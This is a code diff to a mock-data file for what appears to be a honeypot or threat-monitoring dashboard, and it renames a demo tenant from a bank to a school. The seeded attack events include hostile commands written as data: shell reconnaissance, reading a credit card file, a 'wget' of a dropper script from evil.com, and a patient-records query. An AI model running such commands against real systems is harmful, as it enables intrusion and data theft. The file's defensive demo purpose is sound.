@@ -1,12 +1,12 @@
 export const COMPANIES = [
-  { id: "bank-demo", name: "Apex Bank (Demo)", adminEmail: "ciso@apexbank.io", role: "Tenant Admin" },
+  { id: "oakridge-school", name: "Oakridge School (Demo)", adminEmail: "admin@oakridgeschool.edu", role: "Tenant Admin" },
   { id: "clinic-plus", name: "ClinicPlus Health", adminEmail: "secops@clinicplus.io", role: "SOC Admin" },
 ];
 export const WEEKLY_DAYS = ["Sun", "Mon", "Tue", "Wed", "Thu", "Fri", "Sat"];
 export const INITIAL_MOCK_EVENTS = [
-  { company_id: "bank-demo", ip: "185.220.101.45", country: "Germany", day: "Sun", command: "whoami && ls -la", timestamp: new Date(Date.now() - 2400000).toISOString(), risk: "LOW", explanation: "Initial reconnaissance inside decoy shell.", hardening_tip: "Restrict default shell permissions.", source: "local", target_asset: "system_shell", tactic: "Reconnaissance" },
-  { company_id: "bank-demo", ip: "185.220.101.45", country: "Germany", day: "Mon", command: "cat credit_cards.csv", timestamp: new Date(Date.now() - 1320000).toISOString(), risk: "HIGH", explanation: "Attempted card data access; decoy served.", hardening_tip: "Enforce encryption and MFA.", source: "gemini", target_asset: "credit_cards", tactic: "Collection" },
-  { company_id: "bank-demo", ip: "91.214.124.88", country: "Russia", day: "Tue", command: "wget http://evil.com/dropper.sh", timestamp: new Date(Date.now() - 600000).toISOString(), risk: "CRITICAL", explanation: "Payload download; auto-blocked on /real-server.", hardening_tip: "Lock down outbound egress rules.", source: "gemini", target_asset: "payload_delivery", tactic: "Execution" },
+  { company_id: "oakridge-school", ip: "185.220.101.45", country: "Germany", day: "Sun", command: "whoami && ls -la", timestamp: new Date(Date.now() - 2400000).toISOString(), risk: "LOW", explanation: "Initial reconnaissance inside decoy shell.", hardening_tip: "Restrict default shell permissions.", source: "local", target_asset: "system_shell", tactic: "Reconnaissance" },
+  { company_id: "oakridge-school", ip: "185.220.101.45", country: "Germany", day: "Mon", command: "cat credit_cards.csv", timestamp: new Date(Date.now() - 1320000).toISOString(), risk: "HIGH", explanation: "Attempted card data access; decoy served.", hardening_tip: "Enforce encryption and MFA.", source: "gemini", target_asset: "credit_cards", tactic: "Collection" },
+  { company_id: "oakridge-school", ip: "91.214.124.88", country: "Russia", day: "Tue", command: "wget http://evil.com/dropper.sh", timestamp: new Date(Date.now() - 600000).toISOString(), risk: "CRITICAL", explanation: "Payload download; auto-blocked on /real-server.", hardening_tip: "Lock down outbound egress rules.", source: "gemini", target_asset: "payload_delivery", tactic: "Execution" },
   { company_id: "clinic-plus", ip: "104.244.72.11", country: "United States", day: "Wed", command: "SELECT * FROM patients_records;", timestamp: new Date(Date.now() - 900000).toISOString(), risk: "CRITICAL", explanation: "Unauthorized PHI query intercepted.", hardening_tip: "Use parameterized queries.", source: "gemini", target_asset: "patients_db", tactic: "Exfiltration" },
 ];
 export const INITIAL_MOCK_BLACKLIST = [
